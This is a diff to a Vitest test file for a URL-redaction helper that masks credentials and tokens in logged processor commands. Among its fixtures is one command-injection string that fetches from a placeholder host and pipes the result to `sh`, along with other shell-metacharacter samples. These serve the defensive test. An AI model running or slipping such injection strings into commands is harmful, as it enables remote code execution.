@@ -1,5 +1,10 @@
 import { describe, expect, test } from 'vitest';
-import { redactErrorMessage, redactOptionsForLog, redactUrl } from '../../src/shared/urlRedact.js';
+import {
+  redactErrorMessage,
+  redactOptionsForLog,
+  redactProcessorCommand,
+  redactUrl,
+} from '../../src/shared/urlRedact.js';
 
 // Fixture credentials are assembled from parts rather than written inline, so
 // the URLs below do not read as real basic-auth literals to secret scanners.
@@ -178,6 +183,88 @@ describe('urlRedact', () => {
     });
   });
 
+  describe('redactProcessorCommand', () => {
+    test.each([
+      `;curl\${IFS}other.invalid|sh`,
+      '&other&',
+      '$(other)',
+      '`other`',
+      '|other',
+      ';other',
+      '>out',
+      '<in',
+      '{file}',
+      '"other"',
+      "'other'",
+      '\nother',
+      '\\other',
+    ])('keeps shell syntax visible at URL boundaries: %j', (syntax) => {
+      expect(redactProcessorCommand(`tool https://h.invalid/?token=x${syntax}`)).toBe(
+        `tool https://h.invalid/?token=***${syntax}`,
+      );
+      const command = `tool https://x${syntax}@h.invalid`;
+      expect(redactProcessorCommand(command)).toBe(command);
+    });
+
+    test.each(['"', "'"])('keeps %s around a URL with credentials in both places', (quote) => {
+      const url = `https://${USER}:${PASSWORD}@h.invalid/x?a=1&token=value`;
+      expect(redactProcessorCommand(`tool ${quote}${url}${quote} {file}`)).toBe(
+        `tool ${quote}https://***@h.invalid/x?a=1&token=***${quote} {file}`,
+      );
+    });
+
+    test('keeps an ampersand before an scp-style URL', () => {
+      expect(redactProcessorCommand(`tool&${USER}:${PASSWORD}@h.invalid:path`)).toBe('tool&***@h.invalid:path');
+    });
+
+    test.each([
+      `img:tag@sha256:${'ab'.repeat(32)}`,
+      `img:tag@sha512:${'cd'.repeat(64)}`,
+      `registry.example.invalid:5000/team/img:1.2@sha256:${'ef'.repeat(32)}`,
+      `--image=img:tag@sha256:${'ab'.repeat(32)}`,
+    ])('keeps the full image name for a processor pinned by digest: %s', (image) => {
+      const command = `docker run -v a:b ${image} {file}`;
+      expect(redactProcessorCommand(command)).toBe(command);
+    });
+
+    test('still masks a URL ending in what looks like an image digest', () => {
+      const digest = `sha256:${'ab'.repeat(32)}`;
+      expect(redactProcessorCommand(`tool https://${USER}:${PASSWORD}@${digest} {file}`)).toBe(
+        `tool https://***@${digest} {file}`,
+      );
+    });
+
+    test('masks a later query parameter that ends like an image digest', () => {
+      expect(redactProcessorCommand('tool "https://example.invalid/x?ref=main&token=value@sha256:abcd" {file}')).toBe(
+        'tool "https://example.invalid/x?ref=main&token=***" {file}',
+      );
+    });
+
+    test.each(['p%40ss', 'p%40%3Aq'])('masks percent-encoded userinfo on Windows: %s', (password) => {
+      expect(redactProcessorCommand(`tool https://${USER}:${password}@h.invalid/x {file}`, 'win32')).toBe(
+        'tool https://***@h.invalid/x {file}',
+      );
+    });
+
+    test('masks the full percent-encoded token on Windows', () => {
+      expect(redactProcessorCommand('tool https://h.invalid/x?token=ab%2Fcd {file}', 'win32')).toBe(
+        'tool https://h.invalid/x?token=*** {file}',
+      );
+    });
+
+    test.each(['%NAME%', '%CD%', '!NAME!', '^&other'])('keeps cmd.exe syntax visible: %s', (syntax) => {
+      expect(redactProcessorCommand(`tool {file} https://h.invalid/?token=x${syntax}`, 'win32')).toBe(
+        `tool {file} https://h.invalid/?token=***${syntax}`,
+      );
+    });
+
+    test('still masks percent-encoded query keys on POSIX', () => {
+      expect(redactProcessorCommand('tool {file} https://h.invalid/?%74oken=value', 'linux')).toBe(
+        'tool {file} https://h.invalid/?%74oken=***',
+      );
+    });
+  });
+
   describe('redactErrorMessage', () => {
     test('should redact the command line that execFile puts in the error message', () => {
       // Node's execFile rejects with the full command line, so a failed clone
@@ -210,6 +297,20 @@ describe('urlRedact', () => {
   });
 
   describe('redactOptionsForLog', () => {
+    test('masks processor commands on a copy, preserving all other config fields', () => {
+      const command = `tool "https://${USER}:${PASSWORD}@example.invalid/x?ref=main&token=${TOKEN}" {file}`;
+      const processor = { pattern: '*.json', command, timeout: 1234 };
+      const config = { input: { processors: [processor], maxFileSize: 1024 } };
+
+      const logged = redactOptionsForLog(config);
+
+      expect(logged.input).toEqual({
+        maxFileSize: 1024,
+        processors: [{ ...processor, command: 'tool "https://***@example.invalid/x?ref=main&token=***" {file}' }],
+      });
+      expect(config.input.processors[0].command).toBe(command);
+    });
+
     test('should redact every URL-bearing field', () => {
       const url = `https://${TOKEN}@github.com/o/r.git`;
 
